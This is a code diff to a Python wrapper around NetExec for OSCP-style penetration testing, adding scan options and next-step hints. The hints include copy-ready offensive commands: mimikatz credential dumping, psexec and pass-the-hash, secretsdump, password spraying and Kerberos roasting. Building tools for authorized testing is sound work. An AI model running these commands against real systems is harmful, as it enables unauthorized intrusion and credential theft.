@@ -116,6 +116,23 @@ PROTOCOL_PORTS = {
     "winrm":5985,"rdp":3389,"vnc":5900,"mssql":1433,"nfs":2049,
 }
 
+# Web-content wordlist for the directory brute-force hints: a full path, so the
+# command runs from any folder. First one that exists on this machine wins.
+WEB_WORDLIST = next((w for w in (
+    "/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt",
+    "/usr/share/seclists/Discovery/Web-Content/common.txt",
+    "/usr/share/wordlists/dirb/common.txt",
+) if os.path.exists(w)), "/usr/share/wordlists/dirb/common.txt")
+
+
+def web_hint(port: int, tls: bool = False, note: str = "") -> str:
+    """Next-step line for a web service on any port."""
+    url = f"{'https' if tls else 'http'}://{{ip}}" + ("" if port in (80, 443) else f":{port}")
+    k = " -k" if tls else ""
+    return (f"web: whatweb {url}; gobuster dir -u {url}{k} -w {WEB_WORDLIST} -x php,txt,html,bak; "
+            f"nikto -h {url}" + (f"  ({note})" if note else ""))
+
+
 # port -> one-line OSCP next-step hint ({ip} is filled in)
 PORT_HINTS = {
     21:  "anonymous login? ftp {ip}  (try anonymous:anonymous); check version for exploits",
@@ -123,7 +140,7 @@ PORT_HINTS = {
     23:  "telnet {ip} — cleartext, grab banner",
     25:  "smtp user enum: smtp-user-enum -M VRFY -U users.txt -t {ip}",
     53:  "DNS — try zone transfer: dig axfr @{ip} {domain}",
-    80:  "web: whatweb http://{ip}; gobuster dir -u http://{ip} -w dirb/common.txt; nikto -h http://{ip}",
+    80:  web_hint(80),
     88:  "KERBEROS = Domain Controller. kerbrute userenum --dc {ip} -d {domain} /usr/share/seclists/Usernames/Names/names.txt; AS-REP roast",
     110: "pop3 — nc {ip} 110, try creds",
     111: "rpcbind/NFS: rpcinfo {ip}; showmount -e {ip}",
@@ -132,7 +149,7 @@ PORT_HINTS = {
     143: "imap — nc {ip} 143",
     161: "SNMP (udp): snmpwalk -v2c -c public {ip}  (try public/private)",
     389: "ldap: nxc ldap {ip}; ldapsearch -x -H ldap://{ip} -s base namingcontexts",
-    443: "https: whatweb https://{ip}; gobuster dir -u https://{ip} -k -w common.txt; nikto -h https://{ip}",
+    443: web_hint(443, tls=True),
     445: "SMB: nxc smb {ip} --shares; smbclient -L //{ip} -N; enum4linux-ng {ip}  (nxc3 auto-enums shares/SAM/LSA on a valid login)",
     873: "rsync: rsync -av --list-only rsync://{ip}/  (list modules, often anon-readable); then pull a module's files",
     1433:"mssql: nxc mssql {ip}; impacket-mssqlclient {user}:{pass}@{ip}  (try sa)",
@@ -145,7 +162,7 @@ PORT_HINTS = {
     5985:"WinRM: nxc winrm {ip}; evil-winrm -i {ip} -u {user} -p {pass}",
     5986:"WinRM/TLS: nxc winrm {ip}; evil-winrm -i {ip} -u {user} -p {pass} -S  (ignore cert)",
     6379:"redis: redis-cli -h {ip}  (often unauth); try CONFIG GET dir / module load",
-    8080:"web-alt: whatweb http://{ip}:8080; gobuster dir -u http://{ip}:8080 -w common.txt  (Tomcat? /manager, default creds)",
+    8080:web_hint(8080, note="Tomcat? /manager, default creds"),
     8443:"https-alt: whatweb https://{ip}:8443; nikto -h https://{ip}:8443  (ManageEngine/AppManager etc — check for default creds + CVEs by product/version)",
     11211:"memcached: nc {ip} 11211 then 'stats'/'version'; memcdump --servers={ip}  (unauth data)",
     27017:"mongodb: mongosh mongodb://{ip}  (often no auth); show dbs",
@@ -193,7 +210,11 @@ class Success:
     @property
     def is_kerberos(self) -> bool: return self.auth_type == AuthType.KERBEROS
     @property
-    def scope(self) -> str:  return "local" if self.local_auth else "domain"
+    def scope(self) -> str:
+        # SSH, FTP, VNC and NFS have no domain logins: an account that works
+        # there is local to the box. Only Windows protocols without
+        # --local-auth are domain logins.
+        return "local" if (self.local_auth or self.protocol not in WINDOWS_PROTOS) else "domain"
     @property
     def label(self) -> str:  return f"{self.protocol.upper()} ({self.scope})"
 
@@ -212,6 +233,7 @@ class TargetResult:
     share_lines:      list[str]  = field(default_factory=list)   # auto-enum shares
     protocol_lines:   dict[str, list[tuple[str,str]]] = field(default_factory=dict)
     target_info: str = ""; scanned: bool = True; skipped_reason: str = ""
+    target_info_proto: str = ""        # which protocol's banner target_info is
     nmap_ports: list[tuple[int,str,str]] = field(default_factory=list)  # (port, service, version)
     cred_enum:  list[tuple[str,list[str]]] = field(default_factory=list)  # credentialed enum sections
     pivot_subnets: list[str] = field(default_factory=list)   # dual-homed → hidden nets
@@ -378,6 +400,8 @@ def build_suggestions(s: Success, ip: str, hostname: str,
                 if s.is_admin:   # Pwn3d — get a SYSTEM shell / reuse creds elsewhere
                     e += [("psexec (SYSTEM shell)",
                                f"impacket-psexec {qurl_pw}"),
+                          ("mimikatz (in-memory creds — run from SYSTEM shell)",
+                               f"mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""),
                           ("secretsdump (re-dump / other hosts)",
                                f"impacket-secretsdump {qurl_pw}")]
                 else:            # plain user — hunt readable shares for creds
@@ -450,6 +474,8 @@ def build_suggestions(s: Success, ip: str, hostname: str,
                 if s.is_admin:
                     e += [("psexec [PtH] (SYSTEM shell)",
                                f"impacket-psexec {qurl_nopw} -hashes :{ha}"),
+                          ("mimikatz (in-memory creds — run from SYSTEM shell)",
+                               f"mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""),
                           ("wmiexec [PtH]",
                                f"impacket-wmiexec {qurl_nopw} -hashes :{ha}"),
                           ("secretsdump [PtH] (other hosts)",
@@ -558,7 +584,8 @@ def print_target_block(result: TargetResult, extra_hash: str|None,
 
     if result.target_info:
         dc_flag = " [DC]" if result.is_dc else ""
-        print_cme("SMB", ip, 445, host, "[*]", result.target_info + dc_flag)
+        bp = result.target_info_proto or "smb"
+        print_cme(bp.upper(), ip, PROTOCOL_PORTS.get(bp, 445), host, "[*]", result.target_info + dc_flag)
         print(_SEP, flush=True)          # rule under the banner — boxes the host
     print(flush=True)
 
@@ -578,8 +605,10 @@ def print_target_block(result: TargetResult, extra_hash: str|None,
                         if s.protocol in PROTOCOL_PORTS}
         if any(s.protocol == "smb" for s in result.successes):
             authed_ports |= {139, 445}
-        hints = [(p, PORT_HINTS[p]) for p, _, _ in result.nmap_ports
-                 if p in PORT_HINTS and p not in authed_ports]
+        hints = [(p, PORT_HINTS[p] if p in PORT_HINTS
+                  else web_hint(p, tls=("ssl" in svc or "https" in svc)))
+                 for p, svc, _ in result.nmap_ports
+                 if p not in authed_ports and (p in PORT_HINTS or "http" in (svc or "").lower())]
         if hints:
             # fill in domain/user/pass from what we actually have, so the
             # commands are copy-paste ready instead of showing placeholders
@@ -634,13 +663,43 @@ def print_target_block(result: TargetResult, extra_hash: str|None,
     all_hits = sorted(result.successes, key=sort_key)
     if all_hits:
         for s in all_hits:
-            scope = "local" if s.local_auth else "domain"
+            scope = s.scope
             auth  = s.auth_type.value if s.auth_type != AuthType.PASSWORD else "password"
             tag   = f"{s.protocol.upper()}/{scope}/{auth}"
             col, label = privilege_label(s.is_guest, s.is_admin,
-                                         result.is_dc, s.local_auth)
+                                         result.is_dc, scope == "local")
             qual = f"  {col}{label}{RESET}"
             iprint("[+]", f"{s.raw_message}   [{tag}]{qual}")
+        print(flush=True)
+
+    # ── creds that authenticated NOWHERE on this host ───────────────────
+    # Failed [-] lines are hidden unless -v, which made a fully-rejected
+    # credential look like it was never tested at all. Roll each dead cred
+    # up into one line so you can SEE it was tried, where, and why it failed.
+    won_users = {s.user.lower() for s in result.successes if s.user}
+    dead: dict[str, dict] = {}
+    for key, lines in result.protocol_lines.items():
+        proto = key.split("-", 1)[0]
+        for marker, msg in lines:
+            if marker != "[-]":
+                continue
+            user = msg.split(":", 1)[0].split("\\")[-1].strip()
+            if not user:                       # skip the anon/null-session probe
+                continue
+            rec = dead.setdefault(user, {"protos": set(), "reasons": set()})
+            rec["protos"].add(proto)
+            rm = re.search(r"\b[A-Z]{2,}(?:_[A-Z0-9]+)+\b", msg)
+            if rm:
+                rec["reasons"].add(rm.group(0))
+    printed_dead = False
+    for user, rec in dead.items():
+        if user.lower() in won_users:          # it worked somewhere — not dead
+            continue
+        protos = ", ".join(p for p in ALL_PROTOCOLS if p in rec["protos"])
+        reason = " / ".join(sorted(rec["reasons"])) if rec["reasons"] else "rejected"
+        iprint("[-]", f"{user} — no auth on {protos} ({reason})")
+        printed_dead = True
+    if printed_dead:
         print(flush=True)
 
     # ── credentialed enumeration actually pulled with the winning cred ──
@@ -718,27 +777,40 @@ def read_value_or_file(source: str) -> list[str]:
             raise ValueError(f"Cannot read '{source}': {exc}") from exc
     return [source]
 
+def _expand_single(spec: str, max_hosts: int) -> list[str]:
+    """Expand one target spec: CIDR, dash-range (1.2.3.4-6), or plain host."""
+    if "/" in spec:
+        try:
+            net = ipaddress.ip_network(spec, strict=False)
+        except ValueError:
+            return [spec]
+        if net.num_addresses > max_hosts:
+            raise ValueError(f"{spec} expands to {net.num_addresses} hosts "
+                             f"(cap: {max_hosts}). Use --max-cidr-hosts.")
+        hosts = ([net.network_address] if net.num_addresses == 1
+                 else list(net.hosts()))
+        return [str(h) for h in hosts]
+    m = re.match(r'^(\d{1,3}\.\d{1,3}\.\d{1,3}\.)(\d{1,3})-(\d{1,3})$', spec)
+    if m:
+        prefix, start, end = m.group(1), int(m.group(2)), int(m.group(3))
+        if start > end or end > 255:
+            raise ValueError(f"Invalid range: {spec}")
+        count = end - start + 1
+        if count > max_hosts:
+            raise ValueError(f"{spec} expands to {count} hosts "
+                             f"(cap: {max_hosts}). Use --max-cidr-hosts.")
+        return [f"{prefix}{i}" for i in range(start, end + 1)]
+    return [spec]
+
+
 def expand_targets(specs: Iterable[str], max_hosts: int) -> list[str]:
     out: list[str] = []; seen: set[str] = set()
     for raw in specs:
-        spec = raw.strip()
-        if not spec: continue
-        if "/" in spec:
-            try:
-                net = ipaddress.ip_network(spec, strict=False)
-            except ValueError:
-                if spec not in seen: seen.add(spec); out.append(spec)
-                continue
-            if net.num_addresses > max_hosts:
-                raise ValueError(f"{spec} expands to {net.num_addresses} hosts "
-                                 f"(cap: {max_hosts}). Use --max-cidr-hosts.")
-            hosts = ([net.network_address] if net.num_addresses == 1
-                     else list(net.hosts()))
-            for h in hosts:
-                addr = str(h)
+        for chunk in raw.split(","):
+            spec = chunk.strip()
+            if not spec: continue
+            for addr in _expand_single(spec, max_hosts):
                 if addr not in seen: seen.add(addr); out.append(addr)
-        else:
-            if spec not in seen: seen.add(spec); out.append(spec)
     return out
 
 def parse_protocol_list(spec: str|None) -> list[str]:
@@ -799,8 +871,10 @@ class NxcPlus:
                  protocols, log_file, creds_file, json_out, save_file, script_file,
                  workers, target_workers, quiet, verbose, debug, no_port_probe, extra_hash,
                  spray, spray_delay, auto_enum, timeout_skip, deleg=True,
+                 domain=None,
                  nmap=True, nmap_full=False, nmap_top=1000, nmap_rate=5000,
-                 nmap_timeout=300):
+                 nmap_timeout=300, nmap_portlist=""):
+        self.nmap_portlist = nmap_portlist
         self.nmap         = nmap
         self.nmap_full    = nmap_full
         self.nmap_top     = nmap_top
@@ -829,6 +903,7 @@ class NxcPlus:
         self.auto_enum    = auto_enum
         self.timeout_skip = timeout_skip
         self.deleg        = deleg
+        self.domain       = domain
 
         self.creds = self._build_creds()
         # No creds = pure recon mode (discover + nmap only, no auth testing)
@@ -942,7 +1017,8 @@ class NxcPlus:
             return
         frames = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
         i = 0
-        scope = "all 65535 ports" if self.nmap_full else f"top {self.nmap_top} ports"
+        scope = (f"port {self.nmap_portlist}" if self.nmap_portlist
+                 else "all 65535 ports" if self.nmap_full else f"top {self.nmap_top} ports")
         while not future.done() and not self._stop.is_set():
             with self._progress_lock:
                 sys.stderr.write(
@@ -983,6 +1059,8 @@ class NxcPlus:
         if cred.is_kerberos: cmd.append("--use-kcache")
         elif cred.is_hash:   cmd.extend(["-H", cred.secret])
         else:                cmd.extend(["-p", cred.secret])
+        if self.domain and not local_auth:
+            cmd.extend(["-d", self.domain])
         if local_auth:       cmd.append("--local-auth")
         cmd.extend(["--timeout", str(NETEXEC_TIMEOUT), "--log", self.log_file])
         return cmd
@@ -1008,7 +1086,13 @@ class NxcPlus:
     def _nmap_scan(self, ip: str) -> list[tuple[int, str, str]]:
         """Service scan. Default: fast top-ports with -sV. --full: all 65535
         in two stages (find open fast, then -sV only those)."""
-        if self.nmap_full:
+        if self.nmap_portlist:
+            # --ports: service-scan exactly the ports asked for
+            c = ["nmap", "-Pn", "--open", "-sV", "-p", self.nmap_portlist, "-T4", ip, "-oG", "-"]
+            so, _, t = self._run_proc(c, self.nmap_timeout)
+            if t: return []
+            svc = self._parse_nmap_grep(so)
+        elif self.nmap_full:
             c1 = ["nmap", "-Pn", "--open", "-p-", "--min-rate", str(self.nmap_rate),
                   "-T4", ip, "-oG", "-"]
             so1, _, t1 = self._run_proc(c1, self.nmap_timeout)
@@ -1465,7 +1549,12 @@ class NxcPlus:
                     if self.debug:
                         import traceback; traceback.print_exc()
                 result.protocol_lines[key] = lines
-                if tinfo and not result.target_info: result.target_info = tinfo
+                # The host banner is SMB's when SMB answers (OS, domain, signing).
+                # Otherwise the first protocol to answer supplies it, under its own name.
+                tproto = future_to_task[fut][0]
+                if tinfo and (not result.target_info or
+                              (tproto == "smb" and result.target_info_proto != "smb")):
+                    result.target_info = tinfo; result.target_info_proto = tproto
                 for s in successes:
                     (result.guests if s.is_guest else result.successes).append(s)
                 if show_progress:
@@ -1592,6 +1681,7 @@ class NxcPlus:
                     ex.anon_smb = ex.anon_smb or r.anon_smb
                     if r.target_info and not ex.target_info:
                         ex.target_info  = r.target_info
+                        ex.target_info_proto = r.target_info_proto
                         ex.hostname     = r.hostname
                         ex.domain       = r.domain
                         ex.is_dc        = r.is_dc
@@ -1903,7 +1993,7 @@ class NxcPlus:
                             if x.protocol in ALL_PROTOCOLS else 99, int(x.local_auth))):
                 if s.is_guest:
                     continue   # guest-only — anon block covers it
-                scope = "local" if s.local_auth else "domain"
+                scope = s.scope
                 lines.append(f"# ── {s.protocol.upper()} / {scope} — {s.user} ──────────")
                 try:
                     for label, cmd in build_suggestions(
@@ -2313,7 +2403,7 @@ def parse_args() -> argparse.Namespace:
     tgt = p.add_argument_group("TARGET")
     tgt.add_argument("-t", "--target", required=True,
         metavar="TARGET",
-        help="IP, hostname, CIDR, or file of targets (one per line).")
+        help="IP, hostname, CIDR, range (1.2.3.4-6), comma-separated, or file.")
 
     cred = p.add_argument_group("CREDENTIALS (optional — omit for pure recon)")
     cred.add_argument("-u", "--user", required=False,
@@ -2322,9 +2412,17 @@ def parse_args() -> argparse.Namespace:
     cred.add_argument("-p", "--password",
         metavar="PASS",
         help="Password or file of passwords.")
+    cred.add_argument("-U", "--user-file", metavar="FILE",
+        help="File of usernames, one per line (same as giving -u a file, but never read as a literal name).")
+    cred.add_argument("-P", "--pass-file", metavar="FILE",
+        help="File of passwords, one per line (same as giving -p a file).")
     cred.add_argument("-H", "--hash",
         metavar="HASH",
         help="NTLM hash (LM:NT or NT-only). File of hashes also accepted.")
+    cred.add_argument("-d", "--domain",
+        metavar="DOMAIN",
+        help="Domain to authenticate against (passed to nxc as -d). "
+             "Omit to let nxc auto-detect from the target.")
     cred.add_argument("-k", "--kerberos", action="store_true",
         help="Use Kerberos ticket cache ($KRB5CCNAME). Cannot mix with -p/-H.")
 
@@ -2378,6 +2476,9 @@ def parse_args() -> argparse.Namespace:
     recon = p.add_argument_group("RECON (nmap service scan)")
     recon.add_argument("--no-nmap", action="store_true",
         help="Skip the nmap service scan (host discovery + nxc only).")
+    recon.add_argument("--ports", nargs="+", metavar="PORT",
+        help="Service-scan only these ports: 80,21  or  80 21  or  4505-4506. "
+             "(-p is the password, so ports use --ports.)")
     recon.add_argument("--full", action="store_true",
         help="Scan all 65535 TCP ports (two-stage). Default scans the top ports only.")
     recon.add_argument("--nmap-top", type=int, default=1000, metavar="N",
@@ -2406,6 +2507,23 @@ def parse_args() -> argparse.Namespace:
 
 def main() -> int:
     args = parse_args()
+
+    # -U / -P: explicit list files. They fill -u / -p, which already accept a file.
+    for flag, path, dest in (("-U", args.user_file, "user"), ("-P", args.pass_file, "password")):
+        if not path:
+            continue
+        if getattr(args, dest):
+            print(f"{RED}{BOLD}Error:{RESET} use {flag} or -{dest[0]}, not both.", file=sys.stderr); return 1
+        if not os.path.isfile(path):
+            print(f"{RED}{BOLD}Error:{RESET} {flag} file not found: {path}", file=sys.stderr); return 1
+        setattr(args, dest, path)
+
+    portlist = ""
+    if args.ports:
+        portlist = ",".join(x.strip(",") for x in args.ports if x.strip(","))
+        if not re.fullmatch(r"\d{1,5}(-\d{1,5})?(,\d{1,5}(-\d{1,5})?)*", portlist):
+            print(f"{RED}{BOLD}Error:{RESET} --ports takes numbers, e.g. 80,21 or 4505-4506 "
+                  f"(got '{portlist}').", file=sys.stderr); return 1
     configure_colors(args.no_color)
 
     if not shutil.which("nxc"):
@@ -2457,10 +2575,11 @@ def main() -> int:
             extra_hash=extra_hash,
             spray=args.spray, spray_delay=args.spray_delay,
             auto_enum=not args.no_enum, timeout_skip=args.timeout_skip,
-            deleg=not args.no_deleg,
+            deleg=not args.no_deleg, domain=args.domain,
             nmap=not args.no_nmap, nmap_full=args.full,
             nmap_top=args.nmap_top, nmap_rate=args.nmap_rate,
             nmap_timeout=args.nmap_timeout,
+            nmap_portlist=portlist,
         )
     except ValueError as exc:
         print(f"{RED}{BOLD}Error:{RESET} {exc}", file=sys.stderr)
